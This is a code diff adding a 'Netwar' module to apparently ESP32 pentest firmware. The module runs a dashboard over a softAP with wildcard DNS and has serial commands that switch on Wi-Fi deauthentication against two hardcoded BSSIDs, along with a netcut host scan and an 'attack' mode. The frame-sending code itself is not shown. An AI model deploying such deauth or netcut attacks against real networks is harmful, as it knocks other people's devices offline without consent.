+    for (int i = 0; i < 20 && s_dtask; i++) vTaskDelay(pdMS_TO_TICKS(50));
+}
+
+String netwarDeauthStatusLine() {
+    return String("NETWAR DEAUTH ") + (s_deauth ? "ON" : "OFF") +
+           " ch7=fa:92:bf:6d:b8:40 sent=" + String(s_dSent[0]) + " fail=" + String(s_dFail[0]) +
+           " ch9=fa:92:bf:6d:b5:e2 sent=" + String(s_dSent[1]) + " fail=" + String(s_dFail[1]) +
+           " held=" + String(s_dHeld) + " radio-ch=" + String((int)s_radioCh) +
+           " reason=" + String(NETWAR_DEAUTH_REASON) + " pps=" + String(NETWAR_DEAUTH_PPS);
+}
+
+// ---------------------------------------------------------------------------
+// start / stop
+// ---------------------------------------------------------------------------
+
+String netwarDashboardUrl() {
+    if (!s_running) return "http://10.42.0.1/";
+    if (s_ap) return "http://" + WiFi.softAPIP().toString() + "/";
+    return "http://" + WiFi.localIP().toString() + "/";
+}
+
+bool netwarDashboardRunning() { return s_running; }
+
+bool netwarDashboardStart() {
+    if (s_running) return true;
+
+    // Only demand the Wi-Fi *bring-up* budget when the radio is actually off.
+    // A station that is already associated has paid that cost; the old blanket
+    // check then refused Netwar at 25.8 KB free internal / 12.2 KB DMA, which
+    // is exactly the "Netwar does nothing / crashes on the T-Embed" report.
+    // A picker launch comes straight out of a scan, so the driver is already
+    // initialised (mode STA) even though disconnect() left the link down: the
+    // join reuses the scan's buffers, and testing the 15 KB needed for a fresh
+    // esp_wifi_init refused this exact flow at 9.7 KB contiguous DMA with
+    // "Dashboard failed: not enough Wi-Fi memory". Skip the bring-up test when
+    // the radio is up and let the join itself report a real failure.
+    bool radioOn = WiFi.getMode() != WIFI_MODE_NULL;
+    if (WiFi.status() != WL_CONNECTED) {
+        if (!radioOn && !wifiEnsureRadioMem()) {
+            s_lastMsg = "not enough Wi-Fi memory";
+            return false;
+        }
+    } else {
+        (void)wifiEnsureRadioMem();
+    }
+
+    s_id = nwMac();
+    if (s_pickValid) {
+        // The menu flow picked a network: join exactly that one. The serial
+        // `netwar on` path has no picker and keeps the old known-network sweep.
+        s_pickValid = false;
+        WiFi.mode(WIFI_STA);
+        if (WiFi.status() == WL_CONNECTED && WiFi.SSID() == s_pickSsid) {
+            s_staUp = true;
+        } else {
+            WiFi.disconnect(true, true);
+            vTaskDelay(pdMS_TO_TICKS(150));
+            s_staUp = _connectToWifiNetwork(s_pickSsid, s_pickPass, s_pickCh, s_pickBssid);
+            if (!s_staUp) s_staUp = WiFi.isConnected();
+        }
+        if (!s_staUp) {
+            s_lastMsg = "could not join " + s_pickSsid;
+            return false;
+        }
+        Serial.println("Netwar target: " + s_pickSsid + " " + WiFi.localIP().toString());
+    } else {
+        s_staUp = wifiConnecttoKnownNet();
+    }
+
+    // With a station link the page and the lobby share the same ~23 KB. The
+    // softAP takes that pool to ~14 KB with a 7 KB largest block, which is not
+    // enough for the page's TCP socket or a lobby datagram: measured in row
+    // 295, the page answered 000 from the LAN and from an AP client while the
+    // board could still scan. So the AP is raised only when there is no
+    // station link at all; with one, the page is served on the station
+    // address, which every device on the same Wi-Fi can reach.
+    unsigned freeInt = (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL);
+    s_ap = !s_staUp;
+    if (s_ap) {
+        WiFi.mode(s_staUp ? WIFI_AP_STA : WIFI_AP);
+
+        IPAddress apIp(10, 42, 0, 1);
+        WiFi.softAPConfig(apIp, apIp, IPAddress(255, 255, 255, 0));
+        uint8_t ch = s_staUp ? (uint8_t)WiFi.channel() : 6;
+        // Two client slots, not one: a phone with a saved "Grandmas-biscuits"
+        // profile auto-joins and held the only slot, so the next device (an
+        // iPhone in the field report) was refused with "Unable to join this
+        // network" while the page itself was fine. Every slot reserves driver
+        // buffers out of the same internal DRAM, so two, not four.
+        if (!WiFi.softAP(NETWAR_SSID, nwApPass().c_str(), ch, 0, 2)) {
+            // No AP does not mean no dashboard: keep serving the page on the
+            // station address instead of failing the whole start.
+            Serial.printf("[NETWAR] softAP failed (free %u) - page on %s\n",
+                          (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL),
+                          s_staUp ? WiFi.localIP().toString().c_str() : "no Wi-Fi");
+            s_ap = false;
+            if (s_staUp) WiFi.mode(WIFI_STA);
+        }
+        if (s_ap) {
+            // Cache the AP MAC here, on the caller's stack, and report the
+            // channel the radio actually ended up on - the AP and the station
+            // must share it, or the AP clients get a page while the station
+            // link dies.
+            unsigned a[6];
+            s_apMacOk = sscanf(WiFi.softAPmacAddress().c_str(), "%x:%x:%x:%x:%x:%x", &a[0], &a[1],
+                               &a[2], &a[3], &a[4], &a[5]) == 6;
+            for (int i = 0; i < 6 && s_apMacOk; i++) s_apMac[i] = (uint8_t)a[i];
+            Serial.printf("[NETWAR] softAP up on ch %d (asked %u)\n", (int)WiFi.channel(),
+                          (unsigned)ch);
+
+            s_dns = new DNSServer();
+            if (s_dns) s_dns->start(53, "*", WiFi.softAPIP());
+        }
+    } else {
+        WiFi.mode(WIFI_STA);
+        Serial.printf("[NETWAR] AP skipped with a station link (free internal %u) - page on %s\n",
+                      freeInt, WiFi.localIP().toString().c_str());
+    }
+
+    // A plain `new` must not abort: on this board the internal heap can be as
+    // low as ~14 KB once the station is up, and a failed allocation would call
+    // the panic handler. nothrow gives us a null to report instead.
+    s_http = new (std::nothrow) WiFiServer(80);
+    if (!s_http) {
+        s_lastMsg = "not enough RAM for dashboard";
+        if (s_dns) {
+            s_dns->stop();
+            delete s_dns;
+            s_dns = nullptr;
+        }
+        if (s_ap) {
+            WiFi.softAPdisconnect(true);
+            s_ap = false;
+            WiFi.mode(s_staUp ? WIFI_STA : WIFI_OFF);
+        }
+        return false;
+    }
+    s_http->begin();
+    s_http->setNoDelay(true);
+
+    s_udp.begin(NETWAR_PORT);
+
+    s_running = true;
+    // 6 KB of task stack was the last allocation to fail on the T-Embed: after
+    // softAP + DHCP + the DNS server the internal pool is ~10-15 KB, and the
+    // 6 KB request did not fit, so `netwar on` reported "task failed" while
+    // everything else had started. The loop is a 50 ms poll with small locals;
+    // 3 KB is enough. Log the pool so a future failure is self-explanatory.
+    Serial.printf("[NETWAR] internal free %u, largest %u before task\n",
+                  (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL),
+                  (unsigned)heap_caps_get_largest_free_block(MALLOC_CAP_INTERNAL));
+    BaseType_t ok = xTaskCreate(nwLoopTask, "netwar_dash", 4096, nullptr, 2, &s_task);
+    if (ok != pdPASS) {
+        s_running = false;
+        s_http->end();
+        delete s_http;
+        s_http = nullptr;
+        if (s_dns) {
+            s_dns->stop();
+            delete s_dns;
+            s_dns = nullptr;
+        }
+        s_udp.stop();
+        if (s_ap) {
+            WiFi.softAPdisconnect(true);
+            s_ap = false;
+            WiFi.mode(s_staUp ? WIFI_STA : WIFI_OFF);
+        }
+        s_lastMsg = "task failed (free " + String((unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL)) + ")";
+        return false;
+    }
+    s_lastMsg = s_staUp ? "station " + WiFi.localIP().toString() : "AP only (no known Wi-Fi)";
+    return true;
+}
+
+void netwarDashboardStop() {
+    netwarDeauthStop();
+    if (!s_running) return;
+    if (s_standalone) nwStandaloneStop();
+    s_running = false;
+    if (s_task) {
+        // the task deletes itself once it sees s_running == false
+        for (int i = 0; i < 20 && s_task; i++) vTaskDelay(pdMS_TO_TICKS(50));
+    }
+    s_udp.stop();
+    if (s_http) {
+        s_http->end();
+        delete s_http;
+        s_http = nullptr;
+    }
+    if (s_dns) {
+        s_dns->stop();
+        delete s_dns;
+        s_dns = nullptr;
+    }
+    s_ndev = 0;
+    s_targetSsid = "";
+    s_attack = false;
+    s_standalone = false;
+    s_pending = 0;
+    s_hostCount = 0;
+    s_lastMsg = "stopped";
+}
+
+String netwarDashboardStatusLine() {
+    int all, mine, other;
+    nwCounts(all, mine, other);
+    return String("NETWAR DASHBOARD ") + (s_running ? "ON " : "OFF ") + netwarDashboardUrl() + " clients=" +
+           String(WiFi.softAPgetStationNum()) + " lobby=" + String(s_ndev) + " all=" + String(all) +
+           " mine=" + String(mine) + " other=" + String(other) + " pass=" + nwApPass() +
+           (s_attack ? " ACTIVE" : " DISABLED");
+}
+
+// ---------------------------------------------------------------------------
+// screen
+// ---------------------------------------------------------------------------
+
+static void nwDrawScreen() {
+    drawMainBorderWithTitle("Netwar");
+    int all, mine, other;
+    nwCounts(all, mine, other);
+    padprintln("DASHBOARD ON");
+    padprintln(netwarDashboardUrl());
+    padprintln("AP PASS " + nwApPass());
+    padprintln("ALL " + String(all) + "  MINE " + String(mine) + "  OTHER " + String(other));
+    padprintln("esp32 " + (s_staUp ? WiFi.localIP().toString() : WiFi.softAPIP().toString()) + " " +
+               String(s_attack ? "ATTACK" : "READY") + " " + String(s_standalone ? s_hostCount : 0));
+    int shown = 1;
+    for (int i = 0; i < s_ndev && shown < 7; i++, shown++) {
+        padprintln(s_devs[i].role + " " + s_devs[i].ip + " " + s_devs[i].state + " " +
+                   String(s_devs[i].targets));
+    }
+    if (s_ndev > 6) padprintln("... +" + String(s_ndev - 6) + " more");
+    padprintln("BACK keeps it on");
+}
+
+void netwarApp() {
+    if (!netwarDashboardRunning()) {
+        // Show the scan and let the user pick the network under control instead
+        // of silently adopting the first saved one. BACK leaves without starting.
+        if (!nwPickTarget()) return;
+        if (!netwarDashboardStart()) {
+            displayError("Dashboard failed:\n" + s_lastMsg, true);
+            return;
+        }
+    }
+    if (s_staUp && s_hostCount == 0) {
+        s_lastMsg = "scanning hosts...";
+        s_hostCount = netcutScanDevices();
+    }
+    unsigned long last = 0;
+    while (!check(EscPress)) {
+        if (millis() - last > 500) {
+            last = millis();
+            nwDrawScreen();
+        }
+        vTaskDelay(pdMS_TO_TICKS(100));
+    }
+    // leave the service running: the laptop asks for it over USB and the page
+    // stays reachable; `netwar off` (or a reboot) stops it
+    displayInfo("DASHBOARD ON\n" + netwarDashboardUrl(), true);
+}
+
+// ---------------------------------------------------------------------------
+// serial CLI
+// ---------------------------------------------------------------------------
+
+#if !defined(LITE_VERSION)
+uint32_t netwarCommandCallback(cmd *c) {
+    Command cmd(c);
+    String a = cmd.getArgument(0).getValue();
+    a.trim();
+    a.toLowerCase();
+    String b = cmd.getArgument(1).getValue();
+    b.trim();
+    b.toLowerCase();
+    String raw = cmd.getArgument(1).getValue();  // password: case matters
+    raw.trim();
+    if (a == "dashboard") a = b; // `netwar dashboard on`
+
+    if (a == "" || a == "status") {
+        serialDevice->println(netwarDashboardStatusLine());
+        return true;
+    }
+    if (a == "on" || a == "start") {
+        if (netwarDashboardStart())
+            serialDevice->println(String("NETWAR DASHBOARD ON ") + netwarDashboardUrl());
+        else
+            serialDevice->println(String("NETWAR DASHBOARD ERR ") + s_lastMsg);
+        return true;
+    }
+    if (a == "off" || a == "stop") {
+        netwarDashboardStop();
+        serialDevice->println("NETWAR DASHBOARD OFF");
+        return true;
+    }
+    if (a == "ap-pass" || a == "appass") {
+        if (raw == "") {
+            serialDevice->println("NETWAR AP-PASS " + nwApPass());
+            return true;
+        }
+        if (!nwSetApPass(raw)) {
+            serialDevice->println("NETWAR AP-PASS ERR 8-63 characters");
+            return false;
+        }
+        if (s_running) {  // the running AP keeps its old key until restarted
+            netwarDashboardStop();
+            netwarDashboardStart();
+        }
+        serialDevice->println("NETWAR AP-PASS SET " + nwApPass());
+        return true;
+    }
+    if (a == "deauth") {
+        if (b == "" || b == "status") {
+            serialDevice->println(netwarDeauthStatusLine());
+            return true;
+        }
+        if (b == "on") {
+            bool ok = netwarDeauthStart();
+            serialDevice->println(ok ? netwarDeauthStatusLine()
+                                     : String("NETWAR DEAUTH ERR no radio memory"));
+            return ok;
+        }
+        if (b == "off") {
+            netwarDeauthStop();
+            serialDevice->println("NETWAR DEAUTH OFF");
+            return true;
+        }
+        serialDevice->println("NETWAR DEAUTH ERR unknown action (on|off|status)");
+        return false;
+    }
+    serialDevice->println("NETWAR DASHBOARD ERR unknown action (on|off|status|deauth|ap-pass)");
+    return false;
+}
+#endif
+
+void createNetwarCommands(SimpleCLI *cli) {
+#if !defined(LITE_VERSION)
+    Command cmd = cli->addCommand("netwar", netwarCommandCallback);
+    cmd.addPosArg("action", "status");
+    cmd.addPosArg("value", "");
+#endif
+}
